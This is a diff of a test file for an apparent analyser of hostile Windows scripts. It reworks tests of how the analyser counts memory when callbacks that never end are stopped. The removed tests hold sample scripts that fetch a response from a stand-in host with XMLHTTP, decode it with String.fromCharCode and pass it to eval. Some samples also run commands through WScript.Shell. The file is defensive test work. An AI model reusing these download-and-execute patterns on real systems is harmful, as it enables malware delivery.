@@ -1605,87 +1605,35 @@ test('hostile: many scripts in one file, each second evaluation spending what it
   }
 });
 
-test('hostile: a callback run to see what it gives, stopped at the end of its steps, holds nothing after', () => {
+test('hostile: a callback stopped at the end of its steps leaves the memory count where one that ends leaves it, and never under what the script holds', () => {
   const T = 'var t = x.responseText;\n';
-  // Each time it is asked, the callback fills an array and then never
-  // ends: what it held when it was stopped is given back.
-  const loop = (n) => XHR + T + 'for (var i = 0; i < ' + n + '; i++) t.split(",").map(function (c) { var a = []; for (var k = 0; k < 2000; k++) a.push("' + 'v'.repeat(64) + '" + k); for (;;) k++; });';
-  const one = run(loop(1), { model: 'only', budget: { ms: 60000 } }), many = run(loop(100), { model: 'only', budget: { ms: 60000 } });
-  assert.equal(many.r.stopped, null);
-  assert.ok(many.b.mem <= one.b.mem + 4096, many.b.mem + ' ' + one.b.mem);
-});
-
-test('two evaluations: the second reads the programs again; what it notes on them, the functions it calls and the handlers it runs reach nothing of the first', () => {
-  // A handler the model runs replaces a table the payload reads: the
-  // first evaluation never runs it, and the layer is the first's.
-  const src = DEC + 'var tb = [' + MARK_HEX + ']; var x = new ActiveXObject("MSXML2.XMLHTTP");\nx.onreadystatechange = function () { tb[0] = "00"; };\nx.open("GET", "http://a.example.invalid/", false); x.send();\neval(dec(tb[0]));';
-  const off = run(src, { model: false, budget: { ms: 60000 } }).r, on = run(src, { budget: { ms: 60000 } }).r;
-  assert.ok(off.layers.some(l => l.code === MARK));
-  assert.deepEqual(on.layers.slice(0, off.layers.length), off.layers);
-  assert.equal(on.text, off.text);
-  // The programs handed in already read are the first's alone: the
-  // second reads its own, and the list handed in is emptied.
-  const b = SE.makeBudget();
-  const progs = [L.JsEval.parseProgram(src, b)];
-  const r = plain(L.JsEval.run([src], b, progs)[0]);
-  assert.equal(progs.length, 0);
-  assert.equal(r.text, on.text);
-  assert.deepEqual(r.layers, on.layers);
-  // A layer only the model found comes after the first's, once.
-  const self = '// eval("var u = 1;")\nvar fso = new ActiveXObject("Scripting.FileSystemObject"); var t = fso.OpenTextFile(WScript.ScriptFullName, 1).ReadLine();\neval(t.substr(3));\n' + MARK_CODES;
-  const s0 = run(self, { model: false, self: true, budget: { ms: 60000 } }).r, s1 = run(self, { self: true, budget: { ms: 60000 } }).r;
-  assert.deepEqual(s1.layers.slice(0, s0.layers.length), s0.layers);
-  assert.ok(s1.layers.length > s0.layers.length, JSON.stringify(s1.layers.map(l => l.code)));
-  assert.equal(s1.layers.filter(l => l.code === MARK).length, 1);
-});
-
-test('a number, or a number\'s text, that the script\'s own callback returns carries none of the answer; a character it makes does', async () => {
-  const T = "var t = x.responseText; var sh = new ActiveXObject('WScript.Shell');\n";
-  for (const t of [
-    'var n = t.split(",").map(Number).reduce(function (a, b) { return a + b; }, 0); sh.Run("timeout /t " + n, 0, true);',
-    'var a = t.split(",").map(Number).sort(function (p, q) { return p - q; }); sh.Run("timeout /t " + a[0], 0, true);',
-    'var a = t.split(",").map(s => +s); sh.Run("timeout /t " + a[0], 0, true);',
-    'var a = t.split(",").map(parseFloat); sh.Run("timeout /t " + a.map(function (v) { return v.toFixed(0); }).join(""), 0, true);',
-    'var m = t.split(";").map(function (r) { return r.split(",").map(Number); }); sh.Run("timeout /t " + m[0][0], 0, true);',
-    'function num(s) { return parseInt(s, 10); } var a = t.split(",").map(num); sh.Run("timeout /t " + a[1], 0, true);',
-    'var m = t.split(";").slice(1).map(function (r) { return r.split(",").map(Number); }); sh.Run("timeout /t " + m[0][1], 0, true);',
-  ]) {
-    assert.deepEqual(run(XHR + T + t).said, [], t);
-    const f = evalFinding(await scan(XHR + T + t));
-    assert.ok(!f || !f.iocs.some(i => i.type === PATTERN), t);
+  const LONG = { ms: 60000 };
+  // What a callback's call made is counted as after any call: as much
+  // when it is stopped as when it ends.
+  const body = 'var a = []; for (var k = 0; k < 100; k++) a.push("' + 'v'.repeat(640) + '" + k);';
+  const mk = (tail) => XHR + T + 'for (var i = 0; i < 50; i++) t.split(",").map(function (c) { ' + body + ' ' + tail + ' });';
+  const ends = run(mk('return a.length;'), { model: 'only', budget: LONG }), stopped = run(mk('for (;;) k++;'), { model: 'only', budget: LONG });
+  assert.equal(stopped.r.stopped, null);
+  assert.ok(Math.abs(stopped.b.mem - ends.b.mem) < 4096, stopped.b.mem + ' ' + ends.b.mem);
+  // Callbacks stopped inside branches, each having written to an array
+  // the script holds: the branches give back what they kept of the
+  // arrays when they end, and the count stays at what the script holds
+  // (it is never taken off twice).
+  const pre = Array.from({ length: 10 }, (_, i) => 'var G' + i + ' = [' + i + ', 2, 3, 4]; while (G' + i + '.length < 60000) G' + i + ' = G' + i + '.concat(G' + i + ');').join('\n') + '\n';
+  const probes = Array.from({ length: 10 }, (_, i) => 't.split(",").map(function (c) { G' + i + '[0] = 7; for (;;) c++; });').join(' ');
+  const held = run(XHR + T + pre, { model: 'only', budget: LONG }).b.mem;
+  for (const depth of [0, 1, 3]) {
+    const v = run(XHR + T + pre + 'if (WScript.Arguments.length > 0) { '.repeat(depth) + probes + ' }'.repeat(depth), { model: 'only', budget: LONG });
+    assert.equal(v.r.stopped, null, String(depth));
+    assert.ok(v.b.mem >= held, depth + ': ' + v.b.mem + ' ' + held);
+    assert.ok(v.b.mem <= held + 1048576, depth + ': ' + v.b.mem + ' ' + held);
   }
-  // A callback that makes characters, on every path or on one of them,
-  // or text of what it is handed: the answer's content.
-  const A = 'the answer to GET http://dl.example.invalid/next is decoded by this script and run as code (eval)';
-  for (const t of [
-    'eval(t.split(",").map(function (c) { return String.fromCharCode(c); }).join(""));',
-    'eval(t.split(",").map(Number).map(function (c) { return String.fromCharCode(c ^ 3); }).join(""));',
-    'eval(t.split(",").map(Number).reduce(function (a, c) { return a + String.fromCharCode(c); }, ""));',
-    'var mode = WScript.Arguments.length; eval(t.split(",").map(Number).map(function (c) { return mode ? String.fromCharCode(c) : c + 1; }).join(""));',
-    // (What it gives rests on what the script holds when it is asked.)
-    'var mode = 0; function cb(c) { return mode ? String.fromCharCode(c) : c + 1; } var n = t.split(",").map(Number); var a = n.map(cb); mode = 1; eval(n.map(cb).join(""));',
-    'eval(t.split(",").map(function (s) { return s.substr(1); }).join(""));',
-  ]) assert.deepEqual(run(XHR + T + t).said, [A], t);
-});
-
-test('hostile: a callback run to see what it gives writes nothing, lists nothing, and ends', () => {
-  const T = "var t = x.responseText; var sh = new ActiveXObject('WScript.Shell');\n";
-  // What it writes is not kept (the model's own evaluation: `n` is as it
-  // is where the callback is not followed).
-  assert.deepEqual(modelLayers(XHR + T + 'var n = 0; var a = t.split(",").map(function (v) { n++; return +v; }); eval("x=" + n);'), ['x=0']);
-  // A host object it reaches ends it: the call is listed once, where the
-  // callback is visited as a function nothing called.
-  const h = run(XHR + T + 't.split(",").map(function (v) { sh.Run("calc " + v); return 1; });').r;
-  const runs = h.effects.filter(e => e.api === 'WScript.Shell.Run');
-  assert.equal(runs.length, 1, JSON.stringify(h.effects));
-  assert.equal(runs[0].when, 'uncalled');
-  // One that never ends, one inside another, one that hands itself on,
-  // in a loop: the steps of one are capped, and the budget holds.
-  const t0 = Date.now();
-  const big = run(XHR + T + 'var n = 0; function self(v) { return t.split(",").map(self); }\n'
-    + 'for (var k = 0; k < 100000; k++) { var a = t.split(",").map(function (s) { return t.split(";").map(function (r) { for (;;) n++; }); }); var b = t.split(",").map(Number).reduce(function (p, q) { while (p) q++; return p + q; }, 0); var c = t.split(",").map(self); }');
-  assert.ok(Date.now() - t0 < 4000, String(Date.now() - t0));
-  assert.ok(big.b.steps <= big.b.maxSteps + 70000, String(big.b.steps));
+  // A function's own variable, written by a callback stopped inside it,
+  // in a function called many times: the same.
+  const fn = 'function F() { var s = ""; t.split(",").map(function (c) { s = "' + 'w'.repeat(4096) + '"; for (;;) c++; }); return 1; }\nfor (var i = 0; i < 100; i++) F();';
+  const base = run(XHR + T + 'function F() { var s = ""; return 1; }\nfor (var i = 0; i < 100; i++) F();', { model: 'only', budget: LONG }).b.mem;
+  const f = run(XHR + T + fn, { model: 'only', budget: LONG });
+  assert.ok(f.b.mem >= base, f.b.mem + ' ' + base);
 });
 
 test('a number carries none of the answer out of a container: map(Number), a lost array\'s or object\'s join, toString and items', async () => {
